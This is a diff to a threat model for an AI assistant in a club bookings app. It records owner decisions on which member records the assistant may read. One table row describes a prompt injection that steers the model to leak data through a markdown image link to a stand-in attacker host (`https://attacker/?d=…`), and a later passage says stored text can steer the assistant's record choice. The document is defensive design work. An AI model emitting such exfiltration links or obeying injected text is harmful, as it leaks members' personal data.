@@ -134,7 +134,7 @@ flowchart TD
 | T2 | **Tampering** | TB4 | A tool query is coaxed into mutating or reading a secret table. | No model SQL; fixed typed parameterised queries; SELECT-only role on an allowlist that excludes secret tables — and, on a column-restricted relation, excludes the withheld columns at the **server**, so `SELECT "ipAddress"` and `SELECT *` both fail with `42501`; read-only txn + statement timeout (ADR-001, ADR-007). |
 | R1 | **Repudiation** | TB2 | "Who read this member's data, and were they allowed?" | One audit row per tool call: tool id, auth outcome, counts, timing, hash — retained per the audit runbook (ADR-004). |
 | I1 | **Information disclosure** | TB2 | An over-scoped admin reads finance data with only `bookings:view`. | Every tool gates on its own `area:view`, fail-closed; cross-area tools require every area (AND) (ADR-002). |
-| I2 | **Information disclosure** | TB5 | Bulk PII or a raw provider payload is shipped to the model. | Names, email addresses and typed text only behind the personal-details tick; a record's **state** (statuses, dates, amounts, record ids) only for a record the operator chose, one hop from it, or — with the search tick on — one of at most three records an exact search found (owner decision, 18 Dec 2026; AC10; what is still refused is in [ADR-004 §1](decisions/ADR-004-sensitive-context-retention-redaction-audit-metadata.md#still-refused-and-why)); bounded/redacted typed excerpts only; no raw payloads; an acknowledged provider disclosure; retention arranged with the provider on the club's account (ADR-003, ADR-004, ADR-006). |
+| I2 | **Information disclosure** | TB5 | Bulk PII or a raw provider payload is shipped to the model. | Names, email addresses and typed text only behind the personal-details tick; a record's **state** (statuses, dates, amounts, record ids) for a record the operator chose (owner decision, 18 Dec 2026); **with no tick at all**, for the records directly linked to it, one step only (owner decision, 19 Dec 2026, [recorded on pull request #5860](https://github.com/thatskiff33/AlpineClubBookingsNZ/pull/5860#issuecomment-7845491654) and quoted under "Residual risks" below); and — with the search tick on — for one of at most three records an exact search found (the lane's reading of the owner's "GO broader"; AC10; what is still refused is in [ADR-004 §1](decisions/ADR-004-sensitive-context-retention-redaction-audit-metadata.md#still-refused-and-why)); bounded/redacted typed excerpts only; no raw payloads; an acknowledged provider disclosure; retention arranged with the provider on the club's account (ADR-003, ADR-004, ADR-006). |
 | I3 | **Information disclosure** | TB1/TB2 | Credentials leak via a tool, log, audit row, or answer. | Secrets are never in tool scope, never logged/audited/returned; metadata-only status (ADR-001, ADR-004). |
 | I4 | **Information disclosure** | TB7 | An injection in evidence steers the answer to embed authorized in-scope data in a markdown image/link (`![](https://attacker/?d=…)`) that the shell renders, beaconing it out of the admin's browser. | Model answer treated as untrusted output; shell renders inert text only (no auto-image, no arbitrary link, no `data:`); strict `img-src`/`connect-src` CSP blocks egress (ADR-008). |
 | D1 | **Denial of service / spend** | TB3/TB5 | A crafted question drives an unbounded tool loop or spend spike. | Dedicated fail-closed budget; per-round-trip reserve; hard loop-round/tool/timeout bounds; per-IP/admin/global limiters (ADR-005). |
@@ -213,8 +213,9 @@ flowchart TD
   another booking's reference or a member's email address. An admin with the
   **search tick on** asks an ordinary question; the assistant runs the exact search
   the text asked for, the hit joins the question, and its state is read. → Not
-  closed: this is the trade the owner accepted on 18 Dec 2026 (ALP-945) so an
-  operator can ask about a record by its reference. It is bounded on every side:
+  closed: this is the trade the owner's "GO broader" of 18 Dec 2026 (ALP-945)
+  accepted, as the lane read it, so an operator can ask about a record by its
+  reference. It is bounded on every side:
   - only an **exact** search mode joins (reference, id, exact email, provider
     reference); name, mobile, owner, lodge-night, bank-reference and amount searches
     never do, and the list of joining modes is an allow-list pinned by a census;
@@ -234,7 +235,9 @@ flowchart TD
     ADR-008); and each such read is an audit row with origin `search_joined`.
 
   With the search tick off none of this is reachable: the assistant can read only
-  what the operator chose and what is directly linked to it.
+  what the operator chose and, one step only, what is directly linked to it — the
+  linked records' state with no tick, their names only with the personal-details
+  tick.
 
 ## Fail-closed control matrix
 
@@ -277,11 +280,22 @@ Every trigger produces a structured, non-spending, non-mutating fallback
   Choosing a record is consent to read its state; the personal-details tick is kept
   for names, email addresses and typed text; both ticks hold for the conversation,
   each shown as a clearable badge; and a record found by an exact search may join a
-  question, at most three. What that accepts: with search on, the assistant — not
-  the operator — chooses which exactly-searched record to read, and stored text can
-  steer that choice (AC10); a held personal-details tick also covers records chosen
-  or found later in the conversation, and the badge is the control. What is still
-  refused, and why, is listed in
+  question. A held personal-details tick also covers records chosen or found later
+  in the conversation, and the badge is the control.
+  - **No tick, one step (owner, 19 December 2026).** DECIDED, 19 Dec 2026 (owner, decision pop-up in the Sekreton lane session): "Yes, one step (Recommended)". With no tick at all, the assistant may read the state of records directly linked to the one chosen, one step only (identifiers-only reads). Names, emails and typed text still need the personal-details tick.
+    ([decision pop-up record, posted by the lane on pull request #5860](https://github.com/thatskiff33/AlpineClubBookingsNZ/pull/5860#issuecomment-7845491654).)
+    What that accepts: choosing one booking is enough for the state of its owner's
+    membership, its payment and its linked bookings to reach the provider, with
+    nothing ticked. Before ALP-945 those reads needed the tick.
+  - **The search-join bounds are the lane's reading, not the owner's wording.** The
+    owner's recorded answer on search was the free text "GO broader", to a question
+    whose broader option read "Any exact search result: any result from an exact reference, id or email search joins, up to three, with no further hop". The lane read "GO broader" as that option,
+    whose text set the cap of three, exact modes only and no further hop. The
+    one-question lifetime of a searched record is the lane's choice. What it
+    accepts: with search on, the assistant — not the operator — chooses which
+    exactly-searched record to read, and stored text can steer that choice (AC10).
+
+  What is still refused, and why, is listed in
   [ADR-004 §1](decisions/ADR-004-sensitive-context-retention-redaction-audit-metadata.md#still-refused-and-why).
 - **Provider-side processing.** Excerpts are processed outside NZ; mitigated by
   the acknowledged disclosure, bounded/redacted excerpts, opt-in PII, and
